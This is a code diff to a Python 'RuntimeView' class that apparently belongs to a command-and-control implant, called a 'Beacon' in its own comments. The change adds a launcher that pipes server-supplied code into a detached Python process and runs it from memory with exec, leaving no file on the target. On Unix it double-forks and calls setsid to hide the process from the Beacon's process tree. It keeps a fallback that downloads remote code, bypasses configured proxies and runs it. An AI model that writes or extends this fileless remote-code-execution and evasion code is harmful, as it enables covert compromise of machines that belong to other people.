@@ -141,53 +141,103 @@ class RuntimeView:
         import subprocess
         import sys
         result = self._fork_request()
+        if not isinstance(result, dict):
+            return {"ok": False, "error": "fork bootstrap provisioning returned invalid response"}
+        launcher = str(result.get("bootstrap_launcher") or "")
         download_url = str(result.get("download_url") or "")
-        if not download_url:
+        if not launcher and not download_url:
             return {"ok": False, "error": result.get("error") or "fork bootstrap provisioning failed"}
-        # Re-run the full registration/verification bootstrap in a detached
-        # Python process. No shell, /bin/sh, /bin/bash, cmd.exe or
-        # powershell.exe is used here.
-        loader = (
-            "import urllib.request,sys;"
-            "exec(compile(urllib.request.urlopen(sys.argv[1],timeout=30).read(),"
-            "'<fork-bootstrap>','exec'))"
-        )
         env = dict(os.environ)
+        delivery = "stdin_memory" if launcher else "download_url"
         try:
-            if os.name == "nt":
-                flags = getattr(subprocess, "DETACHED_PROCESS", 0) | getattr(subprocess, "CREATE_NEW_PROCESS_GROUP", 0)
-                proc = subprocess.Popen(
-                    [sys.executable, "-c", loader, download_url],
-                    stdin=subprocess.DEVNULL,
-                    stdout=subprocess.DEVNULL,
-                    stderr=subprocess.DEVNULL,
-                    close_fds=True,
-                    creationflags=flags,
-                    shell=False,
-                    env=env,
-                )
+            if launcher:
+                # Preferred path: execute the compressed bootstrap launcher
+                # directly from memory through stdin.  No data-plane download,
+                # no proxy dependency, no shell and no target-side file.
+                child_loader = "import sys;exec(compile(sys.stdin.read(),'<fork-bootstrap>','exec'))"
+                if os.name == "nt":
+                    flags = getattr(subprocess, "DETACHED_PROCESS", 0) | getattr(subprocess, "CREATE_NEW_PROCESS_GROUP", 0)
+                    proc = subprocess.Popen(
+                        [sys.executable, "-c", child_loader],
+                        stdin=subprocess.PIPE,
+                        stdout=subprocess.DEVNULL,
+                        stderr=subprocess.DEVNULL,
+                        close_fds=False,
+                        creationflags=flags,
+                        shell=False,
+                        env=env,
+                    )
+                else:
+                    # Double-fork before exec so the final registration process
+                    # is reparented to init and does not belong to the parent
+                    # Beacon's process tree.  stdin pipe is inherited through
+                    # both forks and the final exec.
+                    daemon = (
+                        "import os,sys;"
+                        "p=os.fork();"
+                        "os._exit(0) if p>0 else None;"
+                        "os.setsid();"
+                        "q=os.fork();"
+                        "os._exit(0) if q>0 else None;"
+                        "os.execv(sys.executable,[sys.executable,'-c',sys.argv[1]])"
+                    )
+                    proc = subprocess.Popen(
+                        [sys.executable, "-c", daemon, child_loader],
+                        stdin=subprocess.PIPE,
+                        stdout=subprocess.DEVNULL,
+                        stderr=subprocess.DEVNULL,
+                        close_fds=True,
+                        shell=False,
+                        env=env,
+                    )
+                try:
+                    proc.stdin.write(launcher.encode("utf-8"))
+                    proc.stdin.flush()
+                finally:
+                    try:
+                        proc.stdin.close()
+                    except Exception:
+                        pass
             else:
-                # Double-fork before exec so the final registration process
-                # is reparented to init and does not belong to the parent
-                # Beacon's process tree.
-                daemon = (
-                    "import os,sys;"
-                    "p=os.fork();"
-                    "os._exit(0) if p>0 else None;"
-                    "os.setsid();"
-                    "q=os.fork();"
-                    "os._exit(0) if q>0 else None;"
-                    "os.execv(sys.executable,[sys.executable,'-c',sys.argv[1],sys.argv[2]])"
+                # Backward-compatible fallback for older servers that only
+                # return a download URL.  Bypass environment HTTP proxies.
+                loader = (
+                    "import sys,urllib.request as u;"
+                    "op=u.build_opener(u.ProxyHandler({}));"
+                    "exec(compile(op.open(sys.argv[1],timeout=30).read(),"
+                    "'<fork-bootstrap>','exec'))"
                 )
-                proc = subprocess.Popen(
-                    [sys.executable, "-c", daemon, loader, download_url],
-                    stdin=subprocess.DEVNULL,
-                    stdout=subprocess.DEVNULL,
-                    stderr=subprocess.DEVNULL,
-                    close_fds=True,
-                    shell=False,
-                    env=env,
-                )
+                if os.name == "nt":
+                    flags = getattr(subprocess, "DETACHED_PROCESS", 0) | getattr(subprocess, "CREATE_NEW_PROCESS_GROUP", 0)
+                    proc = subprocess.Popen(
+                        [sys.executable, "-c", loader, download_url],
+                        stdin=subprocess.DEVNULL,
+                        stdout=subprocess.DEVNULL,
+                        stderr=subprocess.DEVNULL,
+                        close_fds=False,
+                        creationflags=flags,
+                        shell=False,
+                        env=env,
+                    )
+                else:
+                    daemon = (
+                        "import os,sys;"
+                        "p=os.fork();"
+                        "os._exit(0) if p>0 else None;"
+                        "os.setsid();"
+                        "q=os.fork();"
+                        "os._exit(0) if q>0 else None;"
+                        "os.execv(sys.executable,[sys.executable,'-c',sys.argv[1],sys.argv[2]])"
+                    )
+                    proc = subprocess.Popen(
+                        [sys.executable, "-c", daemon, loader, download_url],
+                        stdin=subprocess.DEVNULL,
+                        stdout=subprocess.DEVNULL,
+                        stderr=subprocess.DEVNULL,
+                        close_fds=True,
+                        shell=False,
+                        env=env,
+                    )
         except Exception as exc:
             return {"ok": False, "error": f"fork bootstrap spawn failed: {exc}"}
         return {
@@ -195,7 +245,7 @@ class RuntimeView:
             "mode": "detached_registration",
             "pid": proc.pid,
             "deployment_id": result.get("deployment_id", ""),
-            "download_url": download_url,
+            "delivery": delivery,
             "registration_flow": True,
         }
 
